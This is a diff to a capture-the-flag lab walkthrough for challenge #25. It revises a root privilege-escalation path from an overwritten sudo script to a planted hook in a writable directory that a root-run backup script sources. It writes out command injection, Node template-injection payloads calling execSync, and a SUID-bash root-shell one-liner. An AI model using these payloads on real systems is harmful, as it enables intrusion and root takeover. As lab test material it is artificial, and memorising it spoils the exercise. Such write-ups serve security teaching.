@@ -31,23 +31,28 @@ Leave it that way.
    - or **command injection** at the ping tool `/tools`: host = `127.0.0.1; id`
    Either one runs commands inside the container as `nvapp`.
 
-2. **Look around.** `sudo -l` shows that `nvapp` may run `/usr/local/bin/cleanup.sh` as root
+2. **Look around.** `sudo -l` shows that `nvapp` may run `/usr/local/bin/backup.sh` as root
    with no password:
    ```
-   (root) NOPASSWD: /usr/local/bin/cleanup.sh
+   (root) NOPASSWD: /usr/local/bin/backup.sh
    ```
 
-3. **Spot the misconfiguration.** That script is **world-writable** (`ls -l /usr/local/bin/cleanup.sh`
-   shows `-rwxrwxrwx`). You can rewrite what root is about to run.
+3. **Spot the misconfiguration.** The script itself is **not** writable (`ls -l /usr/local/bin/backup.sh`
+   shows `-rwxr-xr-x`, root-owned). But read it — it **sources every `*.sh` hook** in `/opt/nv/hooks/`,
+   and that directory is owned by `nvapp` and group-writable (`ls -ld /opt/nv/hooks` shows `drwxrwxr-x nvapp`).
+   So you cannot rewrite the root script, but you *can* drop a file it will happily run as root.
 
-4. **Escalate.** Overwrite the script, then run it as root:
+4. **Escalate.** Plant a payload hook, then trigger the root-run script:
    ```sh
-   echo 'cat /root/root_flag.txt' > /usr/local/bin/cleanup.sh
-   sudo /usr/local/bin/cleanup.sh
+   echo 'cat /root/shard25.txt' > /opt/nv/hooks/pwn.sh
+   sudo /usr/local/bin/backup.sh
    ```
-   (Or drop a root shell: `echo 'bash -i' > /usr/local/bin/cleanup.sh; sudo /usr/local/bin/cleanup.sh`.)
+   (Or drop a persistent root shell: `echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /opt/nv/hooks/pwn.sh; sudo /usr/local/bin/backup.sh; /tmp/rootbash -p`.)
 
-5. **Read the root flag** at `/root/root_flag.txt` and submit it on the scoreboard.
+5. **Read the root-only shard** at `/root/shard25.txt`, then finish the NIGHTMARE chain for #25
+   like any other: proof-of-work, `POST /vault {id:25, shard, proof}`, decode the sealed flag, and
+   submit it on the scoreboard. (On this hardened lab the root file holds the *shard*, not the flag
+   itself — being root only gets you the shard; the vault still makes you earn the rest.)
 
 ## How to do step 1 through the browser alone (no shell tooling)
 
@@ -56,8 +61,8 @@ the whole chain from the `/preview` box:
 
 ```
 <%= global.process.mainModule.require('child_process').execSync('sudo -l').toString() %>
-<%= global.process.mainModule.require('child_process').execSync('ls -l /usr/local/bin/cleanup.sh').toString() %>
-<%= global.process.mainModule.require('child_process').execSync("echo 'cat /root/root_flag.txt' > /usr/local/bin/cleanup.sh && sudo /usr/local/bin/cleanup.sh").toString() %>
+<%= global.process.mainModule.require('child_process').execSync('cat /usr/local/bin/backup.sh; ls -ld /opt/nv/hooks').toString() %>
+<%= global.process.mainModule.require('child_process').execSync("echo 'cat /root/shard25.txt' > /opt/nv/hooks/pwn.sh && sudo /usr/local/bin/backup.sh").toString() %>
 ```
 
 ## Reset
